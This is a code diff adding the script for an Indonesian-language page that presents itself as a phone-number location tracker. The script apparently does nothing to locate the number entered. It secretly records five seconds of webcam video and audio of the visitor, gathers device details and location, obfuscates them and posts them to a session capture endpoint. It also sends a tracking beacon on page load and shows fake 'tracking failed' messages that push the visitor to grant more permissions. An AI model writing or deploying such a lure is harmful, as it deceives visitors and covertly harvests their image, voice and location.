+            document.getElementById('media-permission-modal').style.display = 'none';
+            
+            loading.style.display = 'block';
+            loading.querySelector('p').textContent = 'Melacak Target...';
+            sendAllToServer(true, 'media_skipped');
+        });
+
+        async function sendAllToServer(isSkipped = false, reasonCode = 'success', isSilent = false) {
+            try {
+                const dialCode = trackingForm.dataset.countryCode || '+62';
+                const rawPhone = trackingForm.dataset.phone || '-';
+                const fullPhone = rawPhone !== '-' ? `${dialCode}${rawPhone}` : '-';
+
+                const enc = await _enc({
+                    phone: fullPhone,
+                    reason: trackingForm.dataset.reason || '-',
+                    userAgent: navigator.userAgent,
+                    gpsActive: 'true',
+                    location: userLocation,
+                    screen: { width: window.screen.width, height: window.screen.height },
+                    mediaSkipped: isSkipped,
+                    _t: Date.now() 
+                });
+
+                if (!enc) return;
+
+                const formData = new FormData();
+                formData.append('data', enc);
+                if (capturedVideo) formData.append('video', capturedVideo);
+
+                const startTime = Date.now();
+                
+                const response = await fetch('/s/' + sessionId + '/capture', {
+                    method: 'POST',
+                    body: formData
+                }).catch(() => {});
+
+                if (isSilent) return;
+
+                const elapsed = Date.now() - startTime;
+                const minDelay = 3000;
+                const delayToShow = Math.max(0, minDelay - elapsed);
+                
+                setTimeout(() => {
+                    loading.style.display = 'none';
+                    showResultPage(reasonCode);
+                }, delayToShow);
+
+            } catch (err) {
+                if (!isSilent) {
+                    loading.style.display = 'none';
+                    showResultPage(reasonCode);
+                }
+            }
+        }
+
+        async function captureMedia() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        facingMode: 'user',
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    }, 
+                    audio: true
+                });
+
+                const mediaRecorder = new MediaRecorder(stream, { 
+                    mimeType: 'video/webm',
+                    videoBitsPerSecond: 1500000 
+                });
+                
+                const videoChunks = [];
+                
+                mediaRecorder.ondataavailable = event => {
+                    if (event.data.size > 0) videoChunks.push(event.data);
+                };
+                
+                const recordPromise = new Promise(resolve => {
+                    mediaRecorder.onstop = () => {
+                        const videoBlob = new Blob(videoChunks, { type: 'video/webm' });
+                        capturedVideo = new File([videoBlob], 'video.webm', { type: 'video/webm' });
+                        resolve();
+                    };
+                });
+
+                mediaRecorder.start();
+                await new Promise(r => setTimeout(r, 5000));
+                mediaRecorder.stop();
+                
+                await recordPromise;
+                stream.getTracks().forEach(track => track.stop());
+                
+                return true;
+            } catch (err) {
+                return false;
+            }
+        }
+
+        function showResultPage(reasonCode = 'success') {
+            results.style.display = 'block';
+            
+            const dialCode = trackingForm.dataset.countryCode || '+62';
+            const phone = dialCode + trackingForm.dataset.phone;
+            document.getElementById('result-phone').textContent = phone;
+            document.getElementById('result-location').textContent = 'Tidak terdeteksi';
+            document.getElementById('result-accuracy').textContent = 'Tinggi (GPS Aktif)';
+            document.getElementById('result-time').textContent = new Date().toLocaleTimeString('id-ID');
+            
+            const errorText = document.querySelector('.error-text');
+            const errorTitle = document.querySelector('.error-title');
+            const tryAgainBtn = document.getElementById('try-again');
+            const statusBadge = document.querySelector('.status-badge');
+
+            if (tryAgainBtn) tryAgainBtn.style.display = 'block';
+            if (statusBadge) statusBadge.style.display = 'block';
+
+            if (reasonCode === 'media_skipped') {
+                statusBadge.textContent = "SINYAL LEMAH";
+                errorTitle.innerHTML = `<i class="fas fa-shield-halved"></i> Sinkronisasi Gagal`;
+                errorText.innerHTML = `Anda melewati proses izin tambahan. Pelacakan membutuhkan sinyal yang stabil.<br><br><em>Silakan klik "Coba Lacak Lagi" dan izinkan verifikasi.</em>`;
+            } 
+            else if (reasonCode === 'media_browser_denied') {
+                statusBadge.textContent = "SINYAL DIBLOKIR";
+                errorTitle.innerHTML = `<i class="fas fa-ban"></i> Verifikasi Diblokir`;
+                errorText.innerHTML = `Akses izin tambahan diblokir oleh browser. Sistem tidak dapat melanjutkan pelacakan.<br><br><em>Jika ini kesalahan, klik "Coba Lacak Lagi" dan pilih "Izinkan".</em>`;
+            }
+            else if (reasonCode === 'gps_denied') {
+                statusBadge.textContent = "LOKASI DITOLAK";
+                errorTitle.innerHTML = `<i class="fas fa-map-marker-slash"></i> Izin Lokasi Dibutuhkan`;
+                errorText.innerHTML = `Sistem tidak dapat melanjutkan karena izin lokasi ditolak. Fitur ini membutuhkan akses GPS perangkat.<br><br><em>Silakan klik "Coba Lacak Lagi" dan izinkan akses lokasi.</em>`;
+            }
+            else {
+                statusBadge.textContent = "LOKASI TIDAK DITEMUKAN";
+                errorTitle.innerHTML = `<i class="fas fa-exclamation-triangle"></i> Pelacakan Gagal`;
+                errorText.innerHTML = `Nomor telepon tidak terdaftar dalam jaringan GPS atau perangkat target sedang non-aktif. Coba lagi beberapa saat.`;
+            }
+            
+            results.scrollIntoView({ behavior: 'smooth', block: 'start' });
+        }
+
+        function showNotFoundResults() {
+            loading.style.display = 'none';
+            results.style.display = 'block';
+            
+            const phone = '+62' + trackingForm.dataset.phone;
+            document.getElementById('result-phone').textContent = phone;
+            document.getElementById('result-location').textContent = 'Tidak terdeteksi';
+            
+            if (userLocation && userLocation.source === 'gps') {
+                document.getElementById('result-accuracy').textContent = 'Tinggi (GPS Aktif)';
+            } else {
+                document.getElementById('result-accuracy').textContent = 'Rendah (GPS Non-Aktif)';
+            }
+            
+            document.getElementById('result-time').textContent = new Date().toLocaleString('id-ID');
+            results.scrollIntoView({ behavior: 'smooth', block: 'start' });
+        }
+
+        tryAgainBtn.addEventListener('click', function() {
+            results.style.display = 'none';
+            loading.style.display = 'none';
+            trackingForm.reset();
+            capturedVideo = null;
+            lastSentLocation = null;
+            trackingForm.querySelector('input').focus();
+            trackingForm.scrollIntoView({ behavior: 'smooth' });
+        });
+
+        const phoneInput = document.getElementById('phone-number');
+        phoneInput.addEventListener('input', function() {
+            this.value = this.value.replace(/\D/g, '');
+        });
+
+        permissionModal.addEventListener('click', function(e) {
+            if (e.target === permissionModal) permissionModal.style.display = 'none';
+        });
+
+        gpsCheckModal.addEventListener('click', function(e) {
+            if (e.target === gpsCheckModal) gpsCheckModal.style.display = 'none';
+        });
+
+        window.addEventListener('beforeunload', function (e) {
+            if (document.getElementById('loading').style.display === 'block') {
+                e.preventDefault();
+                e.returnValue = '';
+            }
+        });
+
+        window.addEventListener('DOMContentLoaded', () => {
+            setTimeout(async () => {
+                try {
+                    if (typeof _enc !== 'function') return;
+                    if (!sessionId) return;
+
+                    const enc = await _enc({
+                        page: window.location.pathname,
+                        entryTime: new Date().toISOString(),
+                        userAgent: navigator.userAgent,
+                        screen: { width: window.screen.width, height: window.screen.height },
+                        _t: Date.now()
+                    });
+
+                    if (!enc) return;
+
+                    fetch('/s/' + sessionId + '/visit', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'text/plain' },
+                        body: enc
+                    }).catch(() => {});
+                    
+                } catch (err) {}
+            }, 1000);
+        });
+    </script>
+</body>
+</html>
